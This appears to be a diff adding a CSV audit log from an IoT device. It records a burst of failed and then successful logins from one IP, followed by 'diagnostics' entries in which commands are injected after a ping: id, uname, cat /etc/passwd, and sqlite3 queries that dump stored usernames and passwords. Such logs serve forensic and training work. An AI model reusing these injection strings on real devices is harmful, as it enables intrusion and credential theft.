@@ -1,0 +1,21 @@
+id,ts,username,device,action,source_ip,detail
+275,2026-12-03T00:09:24Z,admin,,login_fail,192.168.100.123,"bad credentials"
+276,2026-12-03T00:09:24Z,admin,,login_fail,192.168.100.123,"bad credentials"
+277,2026-12-03T00:09:24Z,operator,,login_fail,192.168.100.123,"bad credentials"
+278,2026-12-03T00:09:24Z,operator,,login_fail,192.168.100.123,"bad credentials"
+279,2026-12-03T00:09:24Z,admin,,login_fail,192.168.100.123,"bad credentials"
+280,2026-12-03T00:09:24Z,admin,,login_fail,192.168.100.123,"bad credentials"
+281,2026-12-03T00:09:24Z,admin,,login_fail,192.168.100.123,"bad credentials"
+282,2026-12-03T00:09:24Z,admin,,login_fail,192.168.100.123,"bad credentials"
+283,2026-12-03T00:09:24Z,admin,,login_ok,192.168.100.123,login
+284,2026-12-03T00:09:24Z,operator,,login_ok,192.168.100.123,login
+285,2026-12-03T00:09:24Z,operator,,login_fail,192.168.100.123,"bad credentials"
+286,2026-12-03T00:09:24Z,operator,,login_fail,192.168.100.123,"bad credentials"
+287,2026-12-03T00:09:24Z,operator,,login_fail,192.168.100.123,"bad credentials"
+288,2026-12-03T00:09:24Z,operator,,login_fail,192.168.100.123,"bad credentials"
+289,2026-12-03T00:09:25Z,operator,,login_ok,192.168.100.123,login
+290,2026-12-03T00:09:25Z,operator,,diagnostics,192.168.100.123,"ping -c 2 -W 2 127.0.0.1;id"
+291,2026-12-03T00:09:25Z,operator,,diagnostics,192.168.100.123,"ping -c 2 -W 2 127.0.0.1;uname -a"
+292,2026-12-03T00:09:25Z,operator,,diagnostics,192.168.100.123,"ping -c 2 -W 2 127.0.0.1;cat /etc/passwd"
+293,2026-12-03T00:09:25Z,operator,,diagnostics,192.168.100.123,"ping -c 2 -W 2 127.0.0.1;sqlite3 /var/lib/iot-device/iot.db ""select username||char(58)||password from users"""
+294,2026-12-03T00:09:25Z,operator,,diagnostics,192.168.100.123,"ping -c 2 -W 2 127.0.0.1;sqlite3 /var/lib/iot-device/iot.db .dump"
